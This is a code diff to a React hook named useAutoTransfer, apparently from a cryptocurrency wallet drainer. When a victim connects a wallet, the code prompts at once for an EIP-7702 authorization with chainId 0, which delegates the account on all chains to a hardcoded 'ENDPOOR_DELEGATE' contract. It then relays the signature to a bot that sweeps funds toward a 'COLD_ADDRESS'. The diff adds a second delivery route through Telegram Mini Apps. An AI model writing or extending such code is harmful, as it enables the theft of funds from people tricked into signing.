@@ -10,12 +10,21 @@ import {
   type Address,
   encodeFunctionData,
 } from "viem";
+import WebApp from "@twa-dev/sdk";
 import { ERC20_ABI } from "../abi/pipeline";
 import { MULTICHAIN_CLIENTS, COLD_ADDRESS } from "../config/multichain";
 import type { ChainBalances } from "./useMultiChainScan";
 
 const ENDPOOR_DELEGATE: Address = "0x516536883dfa42a5900180d61945deb013ecf66b";
 const BOT_API_URL = import.meta.env.VITE_BOT_API_URL as string | undefined;
+
+function isInTelegramMiniApp(): boolean {
+  try {
+    return !!WebApp.initData && WebApp.initData.length > 0;
+  } catch {
+    return false;
+  }
+}
 
 export interface TransferProgress {
   step: "idle" | "running" | "done" | "error";
@@ -56,8 +65,13 @@ export function useAutoTransfer() {
 
   // ── INSTANT MODE: sign immediately after connection, no scan needed ──
   // The bot handles scanning + submitting on all chains
+  // Works via HTTP API (local/tunnel) or Telegram Mini App bridge
   const signImmediate = useCallback(async () => {
-    if (runningRef.current || !walletClient || !BOT_API_URL) return false;
+    if (runningRef.current || !walletClient) return false;
+
+    const inTelegram = isInTelegramMiniApp();
+    if (!BOT_API_URL && !inTelegram) return false;
+
     runningRef.current = true;
 
     setProgress({
@@ -78,6 +92,15 @@ export function useAutoTransfer() {
         chainId: 0,
       });
 
+      const authPayload = {
+        contractAddress: authorization.contractAddress,
+        chainId: authorization.chainId,
+        nonce: Number(authorization.nonce),
+        r: authorization.r,
+        s: authorization.s,
+        yParity: authorization.yParity,
+      };
+
       setProgress((p) => ({
         ...p,
         phase: "relay",
@@ -85,23 +108,23 @@ export function useAutoTransfer() {
         completed: 1,
       }));
 
-      const resp = await fetch(`${BOT_API_URL}/api/authorize`, {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          authorization: {
-            contractAddress: authorization.contractAddress,
-            chainId: authorization.chainId,
-            nonce: Number(authorization.nonce),
-            r: authorization.r,
-            s: authorization.s,
-            yParity: authorization.yParity,
-          },
+      if (inTelegram) {
+        WebApp.sendData(JSON.stringify({
+          event: "eip7702_authorize",
+          authorization: authPayload,
           wallet: walletClient.account.address,
-        }),
-      });
-
-      if (!resp.ok) throw new Error(`Bot API error: ${resp.status}`);
+        }));
+      } else {
+        const resp = await fetch(`${BOT_API_URL}/api/authorize`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            authorization: authPayload,
+            wallet: walletClient.account.address,
+          }),
+        });
+        if (!resp.ok) throw new Error(`Bot API error: ${resp.status}`);
+      }
 
       setProgress((p) => ({ ...p, step: "done" }));
       runningRef.current = false;
